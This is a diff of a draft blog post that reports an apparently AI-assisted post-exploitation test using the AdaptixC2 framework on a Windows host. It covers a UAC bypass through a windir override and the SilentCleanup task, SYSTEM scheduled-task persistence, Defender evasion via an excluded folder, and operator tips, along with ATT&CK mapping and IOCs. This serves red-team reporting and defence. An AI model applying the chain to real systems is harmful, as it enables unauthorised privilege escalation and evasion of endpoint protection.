@@ -8,18 +8,15 @@ tags: ["ai"]
 draft: true
 ---
 
-# Using AI for post exploitation testing with AdaptixC2
+## Using AI for post exploitation testing with AdaptixC2
 
-## The setup:
+### The setup
 
-When ARTEX hit the interwebs the industry seemed to be split in two. 
+When ARTEX hit the interwebs the industry seemed to be split in two.
 
->[!note] Group A: 
-    The AI-pocalypse is here, full compromise in less than three hours, the world is cooked.
+>[!note] Group A: The AI-pocalypse is here, full compromise in less than three hours, the world is cooked.
 
->[!note] Group B: 
-    This is nothing new, we have gone through this with Metasploit, and Sliver, and Cobalt Strike getting into the hands of the adversary.
-
+>[!note] Group B: This is nothing new, we have gone through this with Metasploit, and Sliver, and Cobalt Strike getting into the hands of the adversary.
 
 I'm a Group B person.  I think the technique is cool, but in the same way Metasploit didn't magically make people super hackers, Artex isn't making AI into super hackers.  However, they are operating at a speed that we haven't seen before, and that is where it is catching people off guard.
 
@@ -49,7 +46,7 @@ The chain was then **repeated on a second, independent medium-integrity beacon**
 
 ### Outcome evidence (headline)
 
-```
+```shell
 agent 7ad761a0  username=SYSTEM  process=support_beacon.exe  elevated=true   (run #1)
 agent 7d5b6b31  username=SYSTEM  process=support_beacon.exe  elevated=true   (run #2, repeat)
 
@@ -80,7 +77,7 @@ nt authority\system
 ## 3. Local users enumerated
 
 | Account | Groups | State | Notes |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | `SOCRadar` | Administrators, Users | active | **foothold user** — token is UAC-**filtered** (medium integrity) |
 | `Support` | Administrators, Users | active | last logon 2026-04-13 (admin, unused in final chain) |
 | `johndoe11` | Users | active | never logged on |
@@ -89,7 +86,7 @@ nt authority\system
 
 **Key recon fact**: `whoami /groups` for the foothold shows
 
-```
+```shell
 BUILTIN\Administrators   Alias  S-1-5-32-544  Group used for deny only
 ```
 
@@ -100,7 +97,7 @@ The `Group used for deny only` attribute is the signature of a **UAC-filtered ad
 ## 4. Attack narrative (timeline)
 
 | Time (2026-11-13/14) | Action | Result |
-|---|---|---|
+| --- | --- | --- |
 | 22:20–23:02 | Recon via beacon (`whoami`, `net user`, groups, privs, netstat, tasklist, filesystem) | mapped users; SOCRadar = filtered admin |
 | 23:02–23:20 | Attempted `fodhelper.exe` + `ms-settings` HKCU hijack (classic method 33/67) | **failed** — on 26200 `ms-settings` resolves through the packaged Settings app; registry `(Default)` was remediated; Defender killed beacons |
 | 23:20–23:35 | Attempted `eventvwr.exe` + `mscfile` hijack | **failed** — `eventvwr.msc` path fixed in 26100; beacons killed again |
@@ -126,7 +123,7 @@ whoami /groups
 
 **Evidence** (foothold, medium integrity):
 
-```
+```powershell
 User Name                SID
 ======================== ==============================================
 desktop-oqauud1\socradar S-1-5-21-4106070797-3336806266-2394671834-1001
@@ -135,7 +132,7 @@ BUILTIN\Administrators   Alias  S-1-5-32-544  Group used for deny only
 Mandatory Label\Medium Mandatory Level  Label  S-1-16-8192
 ```
 
-```
+```powershell
 Privilege Name                Description                          State
 ============================= ==================================== ========
 SeShutdownPrivilege           Shut down the system                 Disabled
@@ -191,7 +188,7 @@ Key facts: it runs as the **interactive user at HighestAvailable** (i.e., **elev
 **Rejected (verified against open intel before discarding):**
 
 | Technique | Status on 26200 | Why rejected here |
-|---|---|---|
+| --- | --- | --- |
 | `fodhelper.exe` + `HKCU\Software\Classes\ms-settings` hijack (UACMe 33/67/70) | unfixed, but… | (a) beacon `CreateProcessA` does **not** auto-elevate (only `ShellExecute` triggers AppInfo elevation); (b) on 26200 `ms-settings` resolves via the packaged Settings app; (c) Defender remediates the hijack and killed the beacons |
 | `eventvwr.exe` / `mmc.exe` + `mscfile` hijack (UACMe 25/73) | **fixed in 26100** | EventViewer redesigned; detected |
 | Token theft of `lsass.exe` | n/a | no `SeDebug` in foothold token |
@@ -264,7 +261,7 @@ Write-Output ("windir=" + (Get-ItemProperty -Path 'HKCU:\Environment' -Name 'win
 
 ### 7.3 Stage files on target (via C2 `upload_file`)
 
-```
+```powershell
 cleanmgr.exe  -> C:\Users\SOCRadar\Downloads\system32\cleanmgr.exe
 setenv.ps1    -> C:\Users\SOCRadar\Downloads\setenv.ps1
 resetenv.ps1  -> C:\Users\SOCRadar\Downloads\resetenv.ps1
@@ -307,7 +304,7 @@ powershell -NoProfile -ExecutionPolicy Bypass -File C:\Users\SOCRadar\Downloads\
 
 ### 8.1 Elevated-token evidence (`elev_proof.txt`, written by the elevated hop)
 
-```
+```shell
 Privilege Name                            Description                          State
 ========================================= ================================== ========
 SeDebugPrivilege                          Debug programs                     Disabled
@@ -329,7 +326,7 @@ SeLoadDriverPrivilege                     ...                                Dis
 
 On the SYSTEM beacon:
 
-```
+```shell
 whoami /user  ->  nt authority\system  S-1-5-18
 whoami /priv  ->  SeTcbPrivilege Enabled, SeDebugPrivilege Enabled,
                   SeImpersonatePrivilege Enabled, SeLockMemoryPrivilege Enabled, ...
@@ -351,7 +348,7 @@ Result:
 { "id": "7d5b6b31", "username": "SYSTEM", "process": "support_beacon.exe", "elevated": true }
 ```
 
-```
+```shell
 7d5b6b31 > whoami  ->  nt authority\system
 ```
 
@@ -362,7 +359,7 @@ Result:
 ## 10. MITRE ATT&CK mapping
 
 | Tactic | Technique | Use here |
-|---|---|---|
+| --- | --- | --- |
 | Privilege Escalation | **T1548.002** — Abuse Elevation Control Mechanism: Bypass UAC | `windir` env override + auto-elevated `SilentCleanup` task (Forshaw method) |
 | Privilege Escalation / Persistence | **T1053.005** — Scheduled Task/Job: Scheduled Task | `axsys` / `axsys2` tasks launch the beacon as SYSTEM |
 | Execution | **T1059.003** — Command and Scripting Interpreter: Windows Command Shell; **T1059.001** PowerShell | payload staging, env edits, task control |
@@ -390,7 +387,7 @@ This chain was specifically engineered to evade the **process-tree + registry-cl
 ## 12. Indicators of Compromise (IOCs)
 
 | Type | Indicator |
-|---|---|
+| --- | --- |
 | Registry | `HKCU\Environment\windir` ≠ `C:\Windows` (transient) |
 | Registry (cleanup-confirmed removed) | `HKCU\Software\Classes\ms-settings\shell\open\command`, `...\mscfile\shell\open\command` (earlier failed attempts) |
 | Scheduled tasks | `\axsys`, `\axsys2` — action `C:\Users\SOCRadar\Downloads\support_beacon.exe`, running as SYSTEM |
@@ -419,4 +416,3 @@ This chain was specifically engineered to evade the **process-tree + registry-cl
 3. **`reg.exe` writes are blocked** on this host — use PowerShell `Set-ItemProperty` for registry edits.
 4. **Keep the env override in place until the task actually fires** — `schtasks /run` is asynchronous; restoring `windir` too early makes the task run the real `cleanmgr.exe` (first attempt failed exactly this way).
 5. **Defender exclusions are the weak point.** The whole chain hinged on the `Downloads` exclusion; the beacon binary and payloads lived there untouched while `%TEMP%` payloads were quarantined in minutes.
-
